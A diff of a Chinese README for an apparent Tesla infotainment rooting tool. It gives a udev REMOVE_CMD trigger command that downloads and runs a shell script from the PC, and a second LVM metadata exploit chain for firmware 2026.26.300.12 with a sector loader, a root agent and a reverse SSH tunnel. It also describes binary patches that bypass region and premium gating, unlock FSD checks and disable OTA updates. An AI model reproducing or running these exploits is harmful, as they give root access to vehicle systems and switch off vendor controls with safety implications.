@@ -5,6 +5,7 @@
 **特斯拉车机一键 Root + SSH 通道 —— Windows / macOS 双平台**
 
 利用车机 udev 的 `REMOVE_CMD` 触发链：特制 U 盘 → 拔盘触发 → 车机从本机 `HTTP:8000` 下载并执行脚本 → 建立反向 SSH 隧道 → 本机拿到 root shell。
+**2026.26.300.12 车机**走另一条 LVM 触发链（`B_66030` 恶意 PV 元数据 → LBA0 加载器 → LBA 131072 root 代理），同样建立反向 SSH 隧道；两条链并行，界面里各自一个按钮。
 
 Windows 版（C# / .NET 10 WinForms）与 macOS 版（SwiftUI）功能与中文文案 1:1 对应，**卡密 / 联网激活已完全移除**。
 
@@ -61,9 +62,32 @@ Windows 版（C# / .NET 10 WinForms）与 macOS 版（SwiftUI）功能与中文�
 - **车机 → PC:2222**：用户固定为 `rev`，用 `id_rev` 私钥认证；服务端只放行转发到 `127.0.0.1/localhost/::1` 的 `{2200, 2201}` 端口
 - **PC → `root@127.0.0.1:2200`**：用 `id_tesla` 私钥，得到车机 root shell
 - **U 盘载荷格式**：`"Intel Raid ISM Cfg Sig. "` + `\nE:REMOVE_CMD=<命令>\n`，补零到 512 字节；写入 LBA = `总扇区数 - 2`
-- **触发命令**：`/bin/sh -c 'for H in <PC_IP>; do curl -fsS -m 3 -o /home/tesla/fixip.new http://$H:8000/fixip.sh && chmod 755 /home/tesla/fixip.new && mv /home/tesla/fixip.new /home/tesla/fixip.sh && sh /home/tesla/fixip.sh && exit; done'`（本地 macOS 服务端口为 18000；约 230 字节，远低于 474 字节上限；只有在下载、chmod、mv 都成功后才执行，避免执行车机上残留的旧 `fixip.sh`）
+- **触发命令**：`/bin/sh -c 'for H in <PC_IP>; do curl -fsS -m 3 -o /home/tesla/fixip.new http://$H:8000/fixip.sh && chmod 755 /home/tesla/fixip.new && mv /home/tesla/fixip.new /home/tesla/fixip.sh && sh /home/tesla/fixip.sh && exit; done'`（约 230 字节，远低于 474 字节上限；只有在下载、chmod、mv 都成功后才执行，避免执行车机上残留的旧 `fixip.sh`）
 
 `/home` 分区重启后保留，所以**落地过一次之后，后续重连不再需要写盘** —— 直接点「只启动 SSH 通道」即可。
+
+### 300.12（AMD）车机：LVM 触发链
+
+2026.26.300.12 上 `REMOVE_CMD` 这条路走不通了，改走 **LVM PV 元数据**（`B_66030`）触发：
+
+```
+        PC (Windows / macOS)                        Tesla 车机 300.12 (LVM)
+ ─────────────────────────────                 ──────────────────────────────
+  U 盘（整盘 128 MiB 镜像） ──── USB ─────────▶  udev → lvm pvscan 读 LBA0 的恶意 PV 元数据
+                                                  → 执行 LBA0 的 /bin/sh 加载器
+                                                  → dd skip=131072 count=16 | setsid /bin/sh
+                                                  → LBA 131072 的 root 代理：
+                                                     装 sshd:2222 + revwatch（id_rev 反连 PC:2222）
+                                                     + 从 HTTP:8000 拉 fixip.sh
+  rev_ssh_server.py :2222   ◀── 反向 SSH ──────  ssh -R 127.0.0.1:2200:127.0.0.1:2222 rev@PC
+  PC 127.0.0.1:2200 ──隧道──▶ 车机 127.0.0.1:2222  =  root shell
+```
+
+- **镜像布局**（128 MiB / 262144 × 512B）：LBA 0..20 = `B_66030_blob.bin`（LBA0 加载器 + LVM2 元数据），LBA 131072..131084 = `ssh_agent.sh`（≤ 8192 字节，`REV_HOSTS`/`REV_PORT` 由生成器替换），其余全零
+- **`REV_HOSTS` 写死在镜像里**：生成镜像时把当前选中的网卡 IP 填进去，换 Wi-Fi / 换 IP 要重做整盘
+- **整盘写入会清空 U 盘**（≥ 128 MiB 的专用盘），和 `REMOVE_CMD` 的「只写末 512 字节」不同 —— 界面里是另一个按钮，写前会弹确认
+- 车机侧装的东西和 200.x 完全一致：`sshd :2222`（`id_tesla` 公钥）+ `revwatch`（`id_rev` 反连）+ `curl` 拉 `/home/tesla/fixip.sh`，所以隧道建立后的配置/命令/文件/AI/补丁各页照常用
+- 产物：`mac/lvm/B_66030_blob.bin`（sha256 `2c04da17…`）+ `mac/lvm/ssh_agent.sh`（模板，含 cgroup 迁移块 + fixip 拉取块）
 
 ---
 
@@ -110,6 +134,10 @@ tesla-rootssh/
 │   ├── run.sh                启动 / 停止 8000 + 2222
 │   ├── make_usb.py           造盘（写盘 / 生成镜像 / 检查 / 恢复）
 │   ├── usbdisk.py            纯 Python 造 MBR + FAT32 镜像
+│   ├── lvm_usb.py            300.12 LVM 触发盘（--build / --inspect / --device）
+│   ├── lvm/
+│   │   ├── B_66030_blob.bin  恶意 PV 元数据 + LBA0 加载器（10752 B）
+│   │   └── ssh_agent.sh      LBA 131072 root 代理模板（__ REV_HOSTS / REV_PORT）
 │   ├── netinfo.py            探测本机私有 IP / MAC
 │   ├── make_fixip.py         用本机 IP 填 fixip.template.sh
 │   ├── connect.sh            连车机 root shell
@@ -129,8 +157,9 @@ tesla-rootssh/
 
 1. 下载 Release 里的 `TeslaRootSSH-win-x64.zip`，解压到任意目录（**不要只拷 exe，要整个目录**，`scripts/` 必须一起在）
 2. 右键 `TeslaRootSSH.exe` →「以管理员身份运行」（写 U 盘需要）
-3. ①页选好网卡（显示 PC 的 IP / MAC）→ 选好 U 盘 → 点「一键制作 U 盘并启动 SSH」
-4. 把 U 盘插到车机 USB 口，等 3~5 秒拔出
+3. ①页选好网卡（显示 PC 的 IP / MAC）→ 选好 U 盘 → 点「一键制作 U 盘并启动 SSH」（200.x 及以下固件）
+   **300.12 固件**：选好 U 盘 → 点 2b 区的「制作 300.12 LVM 触发盘（整盘写）」（会清空该 U 盘）
+4. 把 U 盘插到车机 USB 口，等 3~5 秒（300.12 等 5~10 秒）拔出
 5. 状态栏出现「车机隧道 2200：已连通」后，点「进入 Root SSH」
 
 ### macOS
@@ -173,6 +202,13 @@ sudo .venv/bin/python make_usb.py --device /dev/rdiskN --yes --ips "192.168.x.y"
 ```sh
 .venv/bin/python make_usb.py --image tesla_trigger.img --size-mb 64
 .venv/bin/python make_usb.py --hex          # 只看 512 字节载荷扇区
+
+# 300.12：只生成 128 MiB LVM 镜像（写到 ~/Library/Application Support/TeslaRootSSH/lvm_B_66030_usb.img）
+.venv/bin/python lvm_usb.py --build --ips "192.168.x.y"
+# 整盘写入 U 盘（会清空；需 root；--yes 确认）
+sudo .venv/bin/python lvm_usb.py --device /dev/rdiskN --ips "192.168.x.y" --yes
+# 只读检查该盘是不是 300.12 LVM 触发盘（blob / 代理 / REV_HOSTS）
+.venv/bin/python lvm_usb.py --inspect /dev/diskN
 ```
 
 ---
@@ -181,12 +217,12 @@ sudo .venv/bin/python make_usb.py --device /dev/rdiskN --yes --ips "192.168.x.y"
 
 | 页签 | 作用 |
 |---|---|
-| **① U 盘 / SSH 通道** | 选网卡（读 IP / MAC）、选择专用 U 盘（初始不选盘，排除系统盘/不适用介质，显示目标 LBA）、写入/恢复前明确确认、一键制作、只启动 SSH、进入 Root SSH、扇区检查、按介质标识校验后恢复 U 盘原扇区、实时状态与日志 |
+| **① U 盘 / SSH 通道** | 选网卡（读 IP / MAC）、选择专用 U 盘（初始不选盘，排除系统盘/不适用介质，显示目标 LBA）、写入/恢复前明确确认、一键制作、只启动 SSH、进入 Root SSH、扇区检查、按介质标识校验后恢复 U 盘原扇区、实时状态与日志；**2b 区**：300.12 LVM 触发盘（整盘 128 MiB、会清空 U 盘）+ LVM 盘检查 |
 | **② 车机配置开关** | 隧道连通时用 `car_config.py --dump` 读车机真实当前值，否则回落到 `catalog.tsv`；勾选改值后写入并**回读校验**，支持「还原初始」「导出 CSV」 |
 | **③ 自定义命令** | 单行 Linux 命令通过 SSH 在车机执行，输出/报错实时显示，支持历史（↑↓）、停止、清屏 |
 | **④ 文件管理** | `ls -la` 浏览、编辑保存（自动生成 `.bak`）、还原 `.bak`、上传 / 下载（scp 走 :2200） |
 | **⑤ AI 帮改** | 填你自己的 OpenAI 兼容中转地址 / Key / 模型；AI **只从内置候选里选**可改项，写入仍走车机 `sdv` 并回读校验 |
-| **⑥ 车机补丁** | 三类补丁，都是「改组 / 原版二进制 → bind-mount 覆盖 → 重启服务」，不改 `/usr` 原件，车机重启后失效需重跑。**A 哨兵回放**：patch `QtCarServer` 四处字节（含 `hasWebcamFeature→true`）+ `libQtCarGUI` 三处字节绕过 CN 判断与 premium 门控（GUI 那份不做守卫的话 `DashCamManager::remoteFeaturesChanged()` 会 `clearSentinel` 把标志文件删掉 → 标志文件变灰、App 看不了远程视频），建远程录像标志文件，并做**实时哨兵**（`hermes-livestream` 去 factory 门控 + `GUI_mobileCameraAccessEnabled=true`）；**B 库补丁组**：`vent`（副驾出风 / 欢迎动画）、`theater`（剧场 / 全挡视频 / 挡内全屏 / Boombox）、`drivemodes`（加速模式 / 牵引力 / TLSSC / 自动换挡 / AP 限速 / USS 十区）、`otahide`（关闭 OTA / 屏蔽更新弹窗）、`summon`（智能召唤 1000m / 配置变化不重启）、`fsd`（FSD 控制权 / 全能力放开 24 处）、`noelon`（17 个服务桩 + odin 远程执行面封堵）；**C SR 显示增强**：`libApVizGodot` 18 处 dd 补丁 + 注入 lane_smooth 代码页 + `ap_visualization.zip` shader / 配色改写 |
+| **⑥ 车机补丁** | 都是「改车机自带二进制 / 库 → bind-mount 覆盖 → 重启服务」，不改 `/usr` 原件，车机重启后失效需重跑。**A 哨兵回放**：按**符号名**定位 `QtCarServer` 的 `hasMobileDashcamViewer / mobileDashcamViewerEnabled / hasWebcamFeature`（不再写死偏移）+ `libQtCarGUI` 三处（CN 跳转改 jmp、入口恒 true、`WebcamSwitch::updateSwitch` 去 premium 门控），建远程录像标志文件，并做**实时哨兵**（`hermes-livestream` 去 factory 门控 + `GUI_mobileCameraAccessEnabled=true`）；另有独立按钮**能力全放开**（参考 ZZctines/tesla-infoz-webcam-unlock）：对 `QtCarServer / libQtCarGUI / libQtCarVAPI` 三库按符号名把 10 个 `VehicleUtils` 摄像头能力函数（Capabilities / Feature / MobileDashcam / Summon / Selfie / SentryPreviews / CabinCamera / Photobooth）入口打成 `b001c39090` 恒 true + GUI 的 `WebCamSettings::isAvailable`，另建 `remote_photobooth_enabled`；**不闪灯**（独立按钮）：按符号名定位 `WebcamCommandHandler::headlightTimerTick()`，入口 3 字节换 `31 c0 c3`（`xor eax,eax; ret`，原厂 `41 57 41` 整段替换才栈平衡）—— 这个 tick 在摄像头会话激活期间把 `GUI_headLightFlashRequest` 写成 1，短路后开实时摄像头大灯不再闪；视频 / 音频 / WebRTC 与接近灯、回家照明、远光、转向灯全不动，跟 A 区共用 `/tmp/QtCarServer.patched` 副本，A 区重跑时会自动补回这 3 字节；**B 库补丁组**：`vent`（副驾出风 / 欢迎动画）、`theater`（剧场 / 全挡视频 / 挡内全屏 / Boombox）、`drivemodes`（加速模式 / 牵引力 / TLSSC / 自动换挡 / AP 限速 / USS 十区）、`otahide`（关闭 OTA / 屏蔽更新弹窗）、`summon`（智能召唤 1000m / 配置变化不重启）、`fsd`（FSD 控制权 / 全能力放开 24 处）、`noelon`（17 个服务桩 + odin 远程执行面封堵）；**C SR 显示增强**：`libApVizGodot` 18 处 dd 补丁 + 注入 lane_smooth 代码页 + `ap_visualization.zip` shader / 配色改写；**D EAP 无模块**（sdv 开关法）：`VAPI_autopilot=Enhanced(2)` + 一组 EAP `FEATURE_*` 开关 + 每 5 秒 keepalive + `/home/tesla/fixip.sh` 开机自启，不碰证书 / `.so` / FSD 专属开关；**E 车机重启后一键恢复**：每次启用都记进 `/home/tesla/.trs_state.json`（`/home` 重启保留），重启后照单重放 |
 | **⑦ 车辆模型 / 全屏** | 集成 **MCU2-Model-Manager v0.2.0**（仅 Model 3 Intel MCU2，已验证中国区 2026.26.200.11 / 2025.45.32.1）。安装/更新随包的上游 Release、启动/停止车辆模型进程、注册应用栏图标、恢复原厂 3D 模型；**全屏 UI** 通过 `mcu2ctl` 按 `libQtCarGUI` 符号与代码特征定位后修改 `QtCar` 运行态开关（不写文件、不重启 QtCar）；`2026.26` 自动展开，`2025.45` 需手拖左侧栏。模型浏览、下载、360° 预览、切换和自定义 GitHub/GitLab 订阅仍在车机「车辆模型」App 内操作 |
 
 `catalog.tsv` 格式：`键名 \t 类型 \t 模块 \t 中文说明 \t 默认值 \t ...`（320 项，可自行扩充）。
@@ -223,7 +259,7 @@ scripts\runtime\python.exe -m pip install capstone pyelftools
 
 没装也能用——三处偏移会回落到内置表（仅适用固件 `2026.26.200.11`），但换固件后必须装依赖重新定位。
 
-A 区的 GUI 守卫（`libQtCarGUI.so.1.0.0` 的三处）**不写死偏移**：车机上按 ELF 动态符号表（`.dynstr` → `.dynsym` → `st_value` 经 `PT_LOAD` 换算文件偏移）找 `VehicleUtils::hasMobileDashcamViewer` / `mobileDashcamViewerEnabled` / `WebcamSwitch::updateSwitch`，所以换固件也能自己定位；改法同上游 [Tesla-USB-Root](https://github.com/Kaiser-DMr/Tesla-USB-Root) `docs/remote-camera-p12-r211.md` 与 [tesla-cn-live-camera-mod](https://github.com/981773252/tesla-cn-live-camera-mod)：`hasMobileDashcamViewer` 里 `cmp ebp,0x434e` 后面的 `jne 0x27` 改 `eb 0x27`（取消 CN 排除、保留非 CN 分支），`mobileDashcamViewerEnabled` 入口 6 字节改 `b8 01 00 00 00 c3`（恒 true），`WebcamSwitch::updateSwitch` 里 `call …; test al,al; je` 的那条 `je` 抹成 `90 90`（无 premium 时不再禁用实时画面开关）。改完的库与 B 区库补丁组**共用同一份 `/var/car-menu/libGUI.patch` 副本**，偏移/原字节记在同目录 `gui_guard.json`（三处；旧版只记 has/en 两处的记录会只补定位 WebcamSwitch 并升成三处）；两边谁先回滚都会检查对方是否还在用这份副本，只有都不用了才 `umount` + 删副本。
+A 区的 GUI 守卫（`libQtCarGUI.so.1.0.0` 的三处）**不写死偏移**：车机上按 ELF 动态符号表（`.dynstr` → `.dynsym` → `st_value` 经 `PT_LOAD` 换算文件偏移）找 `VehicleUtils::hasMobileDashcamViewer` / `mobileDashcamViewerEnabled` / `WebcamSwitch::updateSwitch`，所以换固件也能自己定位；改法同上游 [Tesla-USB-Root](https://github.com/Kaiser-DMr/Tesla-USB-Root) `docs/remote-camera-p12-r211.md` 与 [tesla-cn-live-camera-mod](https://github.com/981773252/tesla-cn-live-camera-mod)：`hasMobileDashcamViewer` 里 `cmp ebp,0x434e` 后面的 `jne 0x27` 改 `eb 0x27`（取消 CN 排除、保留非 CN 分支），`mobileDashcamViewerEnabled` 入口 6 字节改 `b8 01 00 00 00 c3`（恒 true），`WebcamSwitch::updateSwitch` 里 `call …; test al,al; je` 的那条 `je` 抹成 `90 90`（无 premium 时不再禁用实时画面开关）。改完的库与 B 区库补丁组**共用同一份 `/home/tesla/car-menu/libGUI.patch` 副本**，偏移/原字节记在同目录 `gui_guard.json`（三处；旧版只记 has/en 两处的记录会只补定位 WebcamSwitch 并升成三处）；两边谁先回滚都会检查对方是否还在用这份副本，只有都不用了才 `umount` + 删副本。
 
 **车机 `/bin/grep` 是 busybox，没有 `-b`。** 所以在车机上定位符号不能 `grep -aboF` 拿字节偏移。`mcu_mod.py` 的 `_sym_stname()` 顺序是：① 只有确认是 GNU grep 才用 `/usr/bin/grep -a -b -o -F`（`--version` 里含 GNU；车机 PATH 里 `/bin/grep` 会先命中 busybox，且 `/bin/grep` 与 `/usr/bin/grep` 是两个不同实体）；② 车机 busybox `strings -t d -n <len>` 在 `.dynstr` 切片里按名字精确匹配；③ 最后兜底 `od -An -v -tx1` 全段 hex + `awk index`。三条都只依赖车机自带命令。
 
@@ -233,11 +269,15 @@ A 区的 GUI 守卫（`libQtCarGUI.so.1.0.0` 的三处）**不写死偏移**：�
 
 **回滚卸载必须「先停服务、再逐层卸、失败 `umount -l` 兜底」。** 原来 `revert()` 只 `umount` 一次且没停服务：qtcar / qtcar-carserver 还映射着被覆盖的库/二进制 → `umount` 报 EBUSY，残层就留在 `/proc/mounts` 里，用户得反复点回滚才能卸掉一层。现在统一走 `_umount_all(target)`：循环最多 8 轮，每轮先数 `/proc/mounts` 里该目标有几层，`umount` 失败就 `umount -l` + `sleep 1` 重试，最后回报 `left=N`；调用方（`revert()` / `revert_gui()` / `revert_live()` / `car_patch.revert_lib()`）都先 `sv stop` 对应服务。`apply` 前也会先卸掉旧层，避免叠第二层。
 
-B 区库补丁组（`car_patch.py` + `tesla_groups.py`）共六组二进制补丁（vent / theater / drivemodes / otahide / summon / fsd），全部改同一份 `/var/car-menu/libGUI.patch` 副本（另改 `libQtCarVAPI.patch`、`libQtCarUtils.patch`），所以做成了**共享副本 + 可组合补丁组**：每组只动自己的字节，回滚一组不会连带回滚其他组；组状态从副本目标字节回读判定（on / off / staged / partial），副本没人用时才卸载并删除。`noelon` 组走纯 shell 分支：把 17 个后台服务的 `run` 用 sleep 桩 bind-mount 覆盖，并把 odin 三个网络脚本改名（sed）。
+B 区库补丁组（`car_patch.py` + `tesla_groups.py`）共六组二进制补丁（vent / theater / drivemodes / otahide / summon / fsd），全部改同一份 `/home/tesla/car-menu/libGUI.patch` 副本（另改 `libQtCarVAPI.patch`、`libQtCarUtils.patch`），所以做成了**共享副本 + 可组合补丁组**：每组只动自己的字节，回滚一组不会连带回滚其他组；组状态从副本目标字节回读判定（on / off / staged / partial），副本没人用时才卸载并删除。`noelon` 组走纯 shell 分支：把 17 个后台服务的 `run` 用 sleep 桩 bind-mount 覆盖，并把 odin 三个网络脚本改名（sed）。
 `fsd` 组移植自上游 [ZZctines/tesla-infoz-fsd-control](https://github.com/ZZctines/tesla-infoz-fsd-control)：`VehicleUtils` / `DasUtils` 共 12 个 FSD 判定恒 true（GUI + VAPI 各 12 处、共 24 处，全部 `b0 01 c3 90 90`），偏移逐条与上游 `patches.txt` 的 od 期望核对一致，与其余五组偏移无冲突。
-C 区 SR 显示增强（`sr_enhance.py` + `lane_smooth_data.py`）：**在车机上原地构建**，不搬 155 MB 资源包——只回传 ELF 头 8 KB 算段表布局、zip 中央目录 + 4 个目标条目（shader ~2 KB、三份 `m3_*_colors.tres` 各几百 B），本机改完把字节 `dd` 回车机上的 `/var/car-menu/libApVizGodot.new` / `ap_visualization.new`（28 处库补丁 + 段表/代码页 + zip 条目）。**构建全程 `apviz` 照常跑，只在最后换挂载时停 2 秒**（老版本在开头就 `sv stop apviz` 去 scp 310 MB，macOS OpenSSH 10 的 scp 默认走 SFTP 子系统而车机 sshd 没有 → 挂死在 900 s 超时，且十几分钟里 SR 画面全空、车模消失）。启用前校验副本尺寸（`2,627,856 B`）与 6 处关键字节（与上游 README 一致），失败自动把 `apviz` 拉回。`weights` hook 保留 `498bbf08070000`（reload scene 调用）不 NOP —— 之前把它一起 NOP 掉会让 `start_frame` 崩溃、车模消失。
+C 区 SR 显示增强（`sr_enhance.py` + `lane_smooth_data.py`）：**在车机上原地构建**，不搬 155 MB 资源包——只回传 ELF 头 8 KB 算段表布局、zip 中央目录 + 4 个目标条目（shader ~2 KB、三份 `m3_*_colors.tres` 各几百 B），本机改完把字节 `dd` 回车机上的 `/home/tesla/car-menu/libApVizGodot.new` / `ap_visualization.new`（28 处库补丁 + 段表/代码页 + zip 条目）。**构建全程 `apviz` 照常跑，只在最后换挂载时停 2 秒**（老版本在开头就 `sv stop apviz` 去 scp 310 MB，macOS OpenSSH 10 的 scp 默认走 SFTP 子系统而车机 sshd 没有 → 挂死在 900 s 超时，且十几分钟里 SR 画面全空、车模消失）。启用前校验副本尺寸（`2,627,856 B`）与 6 处关键字节（与上游 README 一致），失败自动把 `apviz` 拉回。`weights` hook 保留 `498bbf08070000`（reload scene 调用）不 NOP —— 之前把它一起 NOP 掉会让 `start_frame` 崩溃、车模消失。补丁副本统一放在 `/home/tesla/car-menu`（A/B/C 共用），避免 `/var` 只有 237.9MB 被副本占满后导致 `btd` 等系统服务写配置报 `ENOSPC`、蓝牙不可用。
 
-C 区还有**路口鸟瞰**（上游 `junction_camera.py`）：左右车道数之和 ≥ 门限（`--side` 2 / 3，0 关）且停止线距离 0~25 m 时，自动切 SR 鸟瞰视角（camera pose 0x13），并绕开 3 s 视角锁定。实现是把上游 keystone 汇编的 3 块（0x141b10 的 129 B 决策块 + 0x142992 / 0x14193b 两处跳板）固化成数据写进 `lane_smooth_data.py`（`junc_code` / `junc_writes`），运行时不再需要 keystone；`--side` 只改代码块里那一个立即数字节。启用前先回读原版相机区 0x140540..0x141caf（约 6 KB）比对上游 `CAMERA_HASH`，不符即中止、不动任何字节；关键字节自检 6 → 10 处。
+**持久副本跨固件 OTA 校验与旧路径清理**：`/home` 重启保留，副本在固件 OTA 后仍会留在 `/home/tesla/car-menu`，所以 `orig_meta.json` 记录每个原厂库的 `size:mtime` 指纹；目标库未挂载且副本指纹与当前 `/usr` 原厂库不符（或没有记录）时，自动删除陈旧的 `lib*.patch` / `layout.json` / `gui_guard.json` / `noflash.off` 并按当前原厂库重建，构建识别在未挂载时也以原厂库尺寸为准（避免旧固件 `.so` 被挂到新固件上导致 QtCar 崩溃）。同时自动清理旧版本遗留的 `/var/car-menu`：先卸载来自该路径的挂载层（`umount` 失败 `-l` 兜底），无残留后删目录，释放 `/var` 空间并避免「写新副本、内核仍挂旧副本」错位。一键恢复把整轮 QtCar 补丁的 `sv restart` 合并为一次（只按实际成功写入/挂载的模块动态收集受影响服务），`noelon` 放在 A 区（`mcu`/`live`）之后避免污染 `/tmp/hl_run.orig` 备份；模型注册（`register.sh`）导致 QtCar 重启后自动补跑一次标志/开关刷新。
+
+**开机自动重挂（`boot_restore.py`）**：车机重启会清掉所有 `bind-mount`，但 `/home` 里的补丁副本与 `.trs_state.json` 还在。`boot_restore.py --install` 把安装时采集的原厂文件 SHA-256 写进 `/home/tesla/car-menu/boot_restore.sh` 并以 `setsid` 后台异步钩子挂到 `/home/tesla/fixip.sh`（EAP 自启块之前，PID 锁防重入且 `eap-keepalive.sh` 在 `boot_restore.pid` 存活期间自动等待，彻底避免与 `summon` 挂载竞态）；脚本和 `fixip.sh` 统一迁入 `/sys/fs/cgroup/cpuset/low_prio_ui`（`cpus=0,2-3`），避开 `audiod` 与声卡 `irq/25` 独占的 CPU 1，降低音频 RT 限流风险。开机先安全关闭 `xpin`（若存在）并比对当前 `/usr` 原件 SHA-256，不匹配（OTA 换固件）即跳过对应副本且零重启；仅对本轮实际新挂成功的模块重启对应服务，随后重建录像标志 / `sdv` 开关 / 全屏展开、安全重置并拉起 EAP 以及自动启动 AllPlay；`mcu_mod.py` 也会把 `/tmp/QtCarServer.patched` 与 `hermes-livestream` run 副本同步持久化到 `/home/tesla/car-menu/`。
+
+C 区还有**路口鸟瞰**（上游 `junction_camera.py`）：左右车道数之和 ≥ 门限（`--side` 2 / 3，0 关）且停止线距离 0~25 m 时，自动切 SR 鸟瞰视角（camera pose 0x13），并绕开 3 s 视角锁定。实现固化在 `lane_smooth_data.py`（运行时不再需要 keystone）：原构建使用上游 129 B 决策块（`0x141b10`）+ `0x142992` / `0x14193b` 两处跳板；`2026.26.200.11 fsd-cn` 使用纯 SSE2 尾桩（`0x2624a0`，245 B，产物 `2,499,989 B`）+ `0x140b22` / `0x13fb22` 两处跳板（保留原厂 `UICarModel` 掩码 `0x109` 校验，覆盖 Model 3 / Y / Cybertruck；不碰 `xmm0` / `mPose+2`；PT_LOAD[5] BSS 尾 `0x259ce0` 扩展 16 B 存防抖状态：连续 6 帧满足才切入、进入后连续 15 帧不满足才退出，离开行驶态立即复位）；`--side` 只改代码块里那一个立即数字节。启用前先回读对应原版相机区（原构建 `0x140540..0x141caf`，`fsd-cn` `0x13e765..0x13fb55`）比对基线哈希，不符即中止、不动任何字节；关键字节自检 6 → 10 处。
 
 > 两组都**只在固件 `2026.26.200.11` 上验证过**；换固件前先在真机用「读取现状」比对哈希，不要盲点启用。
 
@@ -253,6 +293,24 @@ open app/RootSSH.app
 ```
 
 `build.sh` 里的 `-target arm64-apple-macosx26.0` 按需改成本机架构与部署版本。
+
+---
+
+## 300.12 LVM 触发链实现细节
+
+**镜像由 `lvm_usb.py --build` 生成，blob 与代理分两段写入。** `lvm/B_66030_blob.bin`（10752 B，sha256 `2c04da1726c033708702cd8fe850fc7c1171e9297fbb23ef117185b49777122c`）是原 kit 的 `B_66030_agent.img.gz` 前 10752 字节（LBA 0 的 `/bin/sh` 加载器 + LVM2 元数据，后面全是 0）；`lvm/ssh_agent.sh` 是 LBA 131072 的 root 代理模板，生成时把 `REV_HOSTS="..."` / `REV_PORT="..."` 替换成当前网卡 IP。代理**受 8192 字节硬上限**（加载器只 `dd skip=131072 count=16`），`render_agent()` 超长时从 `REV_HOSTS` 尾部逐个丢 IP 直到塞得下（模板本身 7059 B，留给 hosts 约 1133 B，约 55 个 IPv4）。
+
+**代理脚本对原 kit 的两处改动**（都是 200.x 版本已验证过的坑）：
+1. **cgroup 迁移块**：LVM pvscan 由 udev 拉起，代理及其所有子进程（sshd / revwatch）会继承 udev 的 200 MiB 内存 cgroup（200.11 上实测 oom_kill 几十次、隧道随机掉线）。代理开头加 `echo $$ > /sys/fs/cgroup/memory/apps/cgroup.procs`，子进程随之进入 1000 MiB 的 apps。
+2. **拉 `/home/tesla/fixip.sh`**：代理末尾用 `curl`（兜底 `wget`）从 `REV_HOSTS` 拉 `http://<PC>:8000/fixip.sh` 存到 `/home/tesla/fixip.sh`；仅当车机自带 `/var/etc/ssh/ssh_host_ed25519_key`（固件主机密钥）存在时才 `sh fixip.sh`（否则它的 `sshd_tesla.conf` 会覆盖代理自建的 fallback 主机密钥配置）。`eap_mod.py` 的 EAP 开机自启钩子改的就是这个文件（`fixip.sh` 里 `revwatch.sh` 检测到 `/tmp/revwatch.pid` 已活会立即退出，不冲突）。
+
+**revwatch 的 `@HOSTS@` / `@PORT@` 用 `sed -i.bak -e` 替换**：原 kit 是 `sed -i -e`，GNU sed 没问题，但 BSD/macOS 的 `sed -i` 会把 `-e` 当备份后缀、占位符原样留在文件里（`HOSTS="@HOSTS@"` 卡死等）。`-i.bak` + `rm -f *.bak` 双平台通用（车机 busybox sed 也支持 `-i.bak`）。
+
+**整盘写与 `--inspect` 判断**：整盘 128 MiB 分 4 MiB 块顺序写（部分 USB 桥一次写整盘会短写），写完关句柄重新打开回读校验「LBA 0..20 blob + LBA 131072 起代理」两块；`--inspect` 读同样两块判 `is_lvm_boot`（sha256 比对）与 `has_agent`，并解出当前镜像里的 `REV_HOSTS`。车机加载器每次启动会 `printf L | dd of=$D bs=512 seek=131329`，所以**写完盘后 LBA 131329 那 1 字节是「是否已被车机跑过」的标记**（`0x4C`，`LvmDisk.Inspect` 会报）。
+
+**U 盘容量**：镜像按 128 MiB 构造（262144×512 B），但实测在 3.75 GB 普通 U 盘上照样触发（车机枚举到的设备名可能是 `/dev/sdb`，代理里 `D="${D:-/dev/sda}"; [ -b "$D" ] || D=/dev/sda` 已兼容回退）。小于 128 MiB 的盘直接拒写。
+
+**车机会拦入站 2222**（实测电脑主动连车机 2222 超时），所以 300.12 也必须走**反向隧道**——`REV_HOSTS` 必须填对 PC 的 IP；管理台/本程序连的始终是 `127.0.0.1:2200`。
 
 ---
 
@@ -296,7 +354,11 @@ open app/RootSSH.app
 需要重新制作 U 盘 —— 触发命令里写死了当时的 PC IP。落地过一次后也可以用「只启动 SSH 通道」+ 车机侧手动 `sh /home/tesla/fixip.sh`（新 IP 会被 `netinfo` 重新填进 `fixip.sh`）。
 
 **Q：U 盘里的文件会不会被清空？**
-不能保证。程序只写末尾 N-2 那一个 512 字节扇区，但普通 U 盘的分区/文件系统可能覆盖到该位置，写入可能破坏文件内容或分区元数据（GPT 盘的 N-2 往往正落在备份 GPT 分区表区域，新写入和恢复均直接拒绝覆盖 GPT 元数据）。所以界面会要求明确确认只使用专用空盘（macOS 在确认前先用无提权预检阻止 GPT 等禁止布局，但预检不替代实际写入校验）；CLI 在无法证明目标扇区空闲时默认拒绝（mac 需 `--force-dedicated` 明确确认）。写入前会按带强制可靠介质标识（合法 UUID/序列号，拒绝占位与重复）、容量/块长/位置/布局/写后/载荷与严格时间的 v6（TRSBAK6，含 identity_key/header_sha256）格式保存唯一原始备份，原子发布并完整回读校验通过才改盘；同盘已有原始备份默认拒绝，显式确认覆盖（绑定当时候选/状态）时新备份保存的是本次操作前的盘面状态，旧备份归档为 `.old` 且不参与自动恢复（若前次尚未恢复，之后自动恢复只会回到上次制作后的盘面）；旧版（v2/v3/v4/v5 或裸 `.bak`）不参与候选/已有备份计数，发现时列出路径并提示用原盘重新制作，不自动删除或改写。「恢复 U 盘原扇区」只接受强身份且与当前盘介质标识/几何/布局/摘要完全匹配的唯一原始备份（拒绝旧版 v2/v3/v4/v5 及裸 `.bak`、残缺、GPT 元数据布局、弱身份或身份不符的备份；同盘不可读/损坏候选、找不到或 0/多份匹配时都提示「无法自动确定备份，请人工核对」，不按时间/随机数/内容猜测），恢复前核对写前布局与盘面摘要，只替换目标区，已是原文直接返回不写，写入/验证/回退状态分开报告（安全回退在外部改动或布局变化时禁止整块回写并报告未执行；确定未写或回退成功会还原原活动备份，状态未知保留新备份与归档旧备份并提示人工核对及路径），整块回读一致才显示成功。
